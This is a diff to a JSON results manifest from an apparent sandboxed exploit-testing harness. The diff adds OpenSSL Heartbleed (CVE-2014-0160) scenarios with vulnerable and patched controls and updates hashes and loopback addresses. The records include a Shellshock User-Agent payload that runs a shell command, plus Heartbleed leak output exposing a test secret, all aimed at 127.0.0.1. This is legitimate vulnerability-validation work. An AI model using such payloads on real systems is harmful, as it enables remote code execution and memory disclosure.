@@ -1,19 +1,19 @@
 {
-  "commit": "c8d5b61fb7eb13763471bb803956b5261f6477d6",
+  "commit": "3e12ad3b618b04044b82c300cdaddaaa540530c5",
   "images": {
     "bash-4.3-base": {
       "root": "p5-bash-4.3-base-root.ext4",
-      "binary_sha256": "e460e4c33b65d93530bccaffbe77a5d12597b85e8430c53f29cf3a1fd6f2ef93",
+      "binary_sha256": "1112e2743b55e7969e5e36e6c5d0d3508220c15132f3999948e084156c1ff116",
       "payload_count": 5,
-      "httpd_binary_sha256": "a814f9f81d6ff16f42b498119a302d981fe3acd35022ae3310d081280a344c6b",
+      "httpd_binary_sha256": "b0c16b2740487b185ce782c421d1a18200232e9aac860a4022747fdb9d940d09",
       "httpd_config_sha256": "f8dee8c1fe7f3ec650f13918bcfe27efd4e5cfa21fdc7dd07551617d8096aa88",
       "bash_source_sha256": "afc687a28e0e24dc21b988fa159ff9dbcf6b7caa92ade8645cc6d5605cd024d4"
     },
     "bash-5.1.16": {
       "root": "p5-bash-5.1.16-root.ext4",
-      "binary_sha256": "5ca1b4e25d8a9cbbb6bff4203be1b5ca40967e27729d198498ef9e9d9614a886",
+      "binary_sha256": "b6c57fcc752012c2c0cbe3fb2c42a9b95b24fcdc2a35f644d25b04293372b7a9",
       "payload_count": 5,
-      "httpd_binary_sha256": "980c9ff3bf4d6442945079503659c4ba8c162657785c15ab3a326e54be305879",
+      "httpd_binary_sha256": "973de01669fcbe895eb63e40117b575d2e919b298f84b9ab268fa4c50920e6d6",
       "httpd_config_sha256": "f8dee8c1fe7f3ec650f13918bcfe27efd4e5cfa21fdc7dd07551617d8096aa88",
       "bash_source_sha256": "5bac17218d3911834520dad13cd1f85ab944e1c09ae1aba55906be1f8192f558"
     },
@@ -21,15 +21,35 @@
       "root": "p7-exim-4.89-deb9u3-root.ext4",
       "binary_sha256": "77ae9b6c260ffccc6f3c945420bf3edf909b9f556d0b49b4578f5b8feca9765e",
       "payload_count": 9,
-      "source_deb_sha256": "77ae9b6c260ffccc6f3c945420bf3edf909b9f556d0b49b4578f5b8feca9765e",
+      "staged_binary_sha256": "77ae9b6c260ffccc6f3c945420bf3edf909b9f556d0b49b4578f5b8feca9765e",
+      "source_deb_sha256": "480df18070fc3bc9f26223a1917d904f525e777acaf76f31c55bd07afc68af0e",
       "closure_count": 22
     },
     "exim-4.89-deb9u7": {
       "root": "p7-exim-4.89-deb9u7-root.ext4",
       "binary_sha256": "b85f1ae0e8a196442c6c9a17109cb3db12b8c27af739bf1668897e2e2e632089",
       "payload_count": 9,
-      "source_deb_sha256": "b85f1ae0e8a196442c6c9a17109cb3db12b8c27af739bf1668897e2e2e632089",
+      "staged_binary_sha256": "b85f1ae0e8a196442c6c9a17109cb3db12b8c27af739bf1668897e2e2e632089",
+      "source_deb_sha256": "e978b2689c2a556a64d3d5a0e1f3a58291378ba39d41e3096c31b369a7b775c5",
       "closure_count": 22
+    },
+    "openssl-1.0.1c": {
+      "root": "p4-openssl-1.0.1c-root.ext4",
+      "binary_sha256": "9f01e0d9fe9acdb183fa00cc4b902808a0810434dc45c1a48d7a10b322c6d2b7",
+      "payload_count": 8,
+      "libraries": {
+        "libc.so.6": "755a371e86cc9f564ab54f66140747700fb0a103f698f659f2060f707897e09a",
+        "ld-linux-x86-64.so.2": "5fc0940888e9d2e1a00e66d6b1a559c36364ee867683652e1074fa576952cc3f"
+      }
+    },
+    "openssl-1.0.1g": {
+      "root": "p4-openssl-1.0.1g-root.ext4",
+      "binary_sha256": "01b90e42b458465da9042e43254ffcd52d8c7a8e6d345deaeef35f396f8644de",
+      "payload_count": 8,
+      "libraries": {
+        "libc.so.6": "755a371e86cc9f564ab54f66140747700fb0a103f698f659f2060f707897e09a",
+        "ld-linux-x86-64.so.2": "5fc0940888e9d2e1a00e66d6b1a559c36364ee867683652e1074fa576952cc3f"
+      }
     }
   },
   "replaced_legs": {},
@@ -37,7 +57,9 @@
     "P5VulnerableTests": true,
     "P5ControlTests": true,
     "P7VulnerableTests": true,
-    "P7ControlTests": true
+    "P7ControlTests": true,
+    "P4VulnerableTests": true,
+    "P4ControlTests": true
   },
   "records": [
     {
@@ -59,8 +81,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:38277",
-            "generation": "ef95048827548866650a89bf8d67931e"
+            "address": "127.0.0.1:38611",
+            "generation": "47142dcf69552ec854db570821666df9"
           },
           "stats": {
             "accepted": 1,
@@ -74,8 +96,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:38089",
-            "generation": "f89fbb3609bcac004f062b64d3e8ca4f"
+            "address": "127.0.0.1:42225",
+            "generation": "b1adec0c0840d14af3f6fc407c04857d"
           },
           "stats": {
             "accepted": 2,
@@ -101,9 +123,9 @@
           "requests": 7
         },
         {
-          "connections": 7,
+          "connections": 6,
           "last": "POST /cgi-bin/bash HTTP/1.0\r\nUser-Agent: () { :;}; /bin/sh -c id>/scratch/rce-sentinel\r\n\r\n",
-          "requests": 7
+          "requests": 6
         }
       ],
       "ingresses": [
@@ -111,8 +133,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:42449",
-            "generation": "782eca4ac594a897e8247e07153d6b6e"
+            "address": "127.0.0.1:35997",
+            "generation": "0bc6e47ffb05f499967f520e7c34ccfe"
           },
           "stats": {
             "accepted": 7,
@@ -126,13 +148,13 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:36985",
-            "generation": "241aa1a62c977613c34453f69bac4fc3"
+            "address": "127.0.0.1:39463",
+            "generation": "8ebd1071906d402c3beb4a6fd1c8897e"
           },
           "stats": {
-            "accepted": 7,
+            "accepted": 6,
             "rejected": 0,
-            "forwarded": 7,
+            "forwarded": 6,
             "failed": 0,
             "revoked": false
           }
@@ -179,8 +201,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:35141",
-            "generation": "e8512601d0615d14f93352355ae85858"
+            "address": "127.0.0.1:33041",
+            "generation": "f5f8ab021a6f99203373e50d3fe7f8f0"
           },
           "stats": {
             "accepted": 4,
@@ -194,8 +216,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:40937",
-            "generation": "27dc23da7ea3f70e3bd7bcb35c8320cc"
+            "address": "127.0.0.1:36113",
+            "generation": "ed1e85cdc9e9b39752dc91949fbe7af2"
           },
           "stats": {
             "accepted": 4,
@@ -235,8 +257,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:42361",
-            "generation": "1d80eb6ad505c744de384cf2dcce5379"
+            "address": "127.0.0.1:42677",
+            "generation": "6471e900dbfbca4af68d975228ed8129"
           },
           "stats": {
             "accepted": 3,
@@ -250,8 +272,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:33235",
-            "generation": "c89df5ccdf07f36de9db170a4d6f2146"
+            "address": "127.0.0.1:40505",
+            "generation": "ade56ffd1d3fcd92f04adfa57dc6699c"
           },
           "stats": {
             "accepted": 3,
@@ -285,9 +307,9 @@
       "scenario": "p5_control_positive",
       "apps": [
         {
-          "connections": 2,
+          "connections": 1,
           "last": "POST /cgi-bin/sh HTTP/1.0\r\nContent-Length: 78\r\n\r\no=$(cat /etc/sovereign-image);printf \"Content-Type: text/plain\\r\\n\\r\\n%s\" \"$o\"",
-          "requests": 2
+          "requests": 1
         },
         {
           "connections": 0,
@@ -300,13 +322,13 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:42057",
-            "generation": "8d98cebfd3a224639b3beb7893ec89df"
+            "address": "127.0.0.1:43375",
+            "generation": "5eaf038db74adb03c98e9f03af030f2d"
           },
           "stats": {
-            "accepted": 2,
+            "accepted": 1,
             "rejected": 0,
-            "forwarded": 2,
+            "forwarded": 1,
             "failed": 0,
             "revoked": false
           }
@@ -315,8 +337,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:44965",
-            "generation": "70cb20f2ca7a3d21b53d2043283148f4"
+            "address": "127.0.0.1:40949",
+            "generation": "42fa5f9edf9f842d168a18c307c3d2f6"
           },
           "stats": {
             "accepted": 0,
@@ -351,8 +373,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:43551",
-            "generation": "ffb10464b3705fbba30724f09e855d9b"
+            "address": "127.0.0.1:46255",
+            "generation": "f3bfe8e151bf937fb62097156f29fc5e"
           },
           "stats": {
             "accepted": 3,
@@ -366,8 +388,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:40267",
-            "generation": "3dc986e8bfce773e414d423779bbfc1b"
+            "address": "127.0.0.1:46563",
+            "generation": "a79c7aff4740c0d905c1426a174e885f"
           },
           "stats": {
             "accepted": 3,
@@ -415,8 +437,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:32881",
-            "generation": "40cd5038613464e81c20f295cfa3963c"
+            "address": "127.0.0.1:42291",
+            "generation": "cd0a0b3fa196ec3954c0a826d01b95bc"
           },
           "stats": {
             "accepted": 3,
@@ -430,8 +452,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:42247",
-            "generation": "87283ec11e8299292f3a20c071a34d5c"
+            "address": "127.0.0.1:33261",
+            "generation": "0711c5f074f6fc246ed76c7b5d1a2306"
           },
           "stats": {
             "accepted": 3,
@@ -467,8 +489,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:33005",
-            "generation": "2a79c8c86a0bb3baab127e0eb07bbc1b"
+            "address": "127.0.0.1:41297",
+            "generation": "24aaf592778082bd3254c753833f9ebc"
           },
           "stats": {
             "accepted": 3,
@@ -482,8 +504,8 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:36863",
-            "generation": "06002af94e732fe43671de294f7e77f1"
+            "address": "127.0.0.1:45879",
+            "generation": "7afd96dd10ac51d6667b73a58d0a6b2a"
           },
           "stats": {
             "accepted": 3,
@@ -532,8 +554,8 @@
           "principal": "alpha",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:41833",
-            "generation": "df9fa7f7f302383a858a2170148802f5"
+            "address": "127.0.0.1:35419",
+            "generation": "7bd1df708ccd0520fb3097b9b7f87a8d"
           },
           "stats": {
             "accepted": 3,
@@ -547,8 +569,237 @@
           "principal": "beta",
           "ready": {
             "ready": true,
-            "address": "127.0.0.1:39287",
-            "generation": "b1a97dcdba7fad5ee7a4e9108e9d065a"
+            "address": "127.0.0.1:35117",
+            "generation": "5074cd3535ca2e3089b044bc018cea4f"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "positive_control": true,
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p4_cve_2014_0160_leak",
+      "apps": [
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        },
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:33521",
+            "generation": "a55727a665f17fd4c9533bcc15d72448"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:33329",
+            "generation": "fd155d4b9b1d5d8afabc06c1378b29b0"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "exploit_result": "SUCCEEDED",
+      "evidence": [
+        {
+          "principal": "alpha",
+          "hit": true,
+          "view": "UP=1 N1=528 N2=528 N3=8192\n\u0018\u0003\u0001@\u0000\u0002\ufffd\ufffdsovereign-p4-secret-markerPPPP4PSRV=_lib.c:177:\nbad gethostbyaddr\n"
+        },
+        {
+          "principal": "beta",
+          "hit": true,
+          "view": "UP=1 N1=528 N2=528 N3=8192\n\u0018\u0003\u0001@\u0000\u0002\ufffd\ufffdsovereign-p4-secret-markerPPPP4PSRV=_lib.c:177:\nbad gethostbyaddr\n"
+        }
+      ],
+      "note": "the heartbeat copy overruns the record buffer and leaks the previous connection's secret (CVE-2014-0160): pinned transaction bytes, guest loopback wire, host-read sentinel channel",
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p4_positive_control_serving",
+      "apps": [
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        },
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:43011",
+            "generation": "bc202dd9fb5d32f4d2d5c8ad1e72a4ae"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:34007",
+            "generation": "731c91bb7472338ff9911238767c3278"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "positive_control": true,
+      "note": "the compiled pinned client round-trips the ClientHello against s_server on the guest loopback and publishes UP=1 on both principals",
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p4_patched_control_no_leak",
+      "apps": [
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        },
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:34719",
+            "generation": "6f6f4bc14978b2afca8229782540cf86"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:44317",
+            "generation": "92e390d0a1015858654d53060e934204"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        }
+      ],
+      "gateway_requests": 0,
+      "management_configuration_unchanged": true,
+      "exploit_result": "FAILED",
+      "note": "identification claim holds: same pinned bytes, the fixed heartbeat echoes only its request (no overrun)",
+      "attempts": [
+        {
+          "principal": "alpha",
+          "hit": false
+        },
+        {
+          "principal": "beta",
+          "hit": false
+        }
+      ],
+      "target_host": "127.0.0.1"
+    },
+    {
+      "scenario": "p4_control_positive",
+      "apps": [
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        },
+        {
+          "connections": 0,
+          "last": "",
+          "requests": 0
+        }
+      ],
+      "ingresses": [
+        {
+          "principal": "alpha",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:33711",
+            "generation": "1066fb0c8864ed7cf7b1a4973d6974e4"
+          },
+          "stats": {
+            "accepted": 0,
+            "rejected": 0,
+            "forwarded": 0,
+            "failed": 0,
+            "revoked": false
+          }
+        },
+        {
+          "principal": "beta",
+          "ready": {
+            "ready": true,
+            "address": "127.0.0.1:42555",
+            "generation": "7fe86d9d9e58d1ac7371872367c6aab1"
           },
           "stats": {
             "accepted": 0,
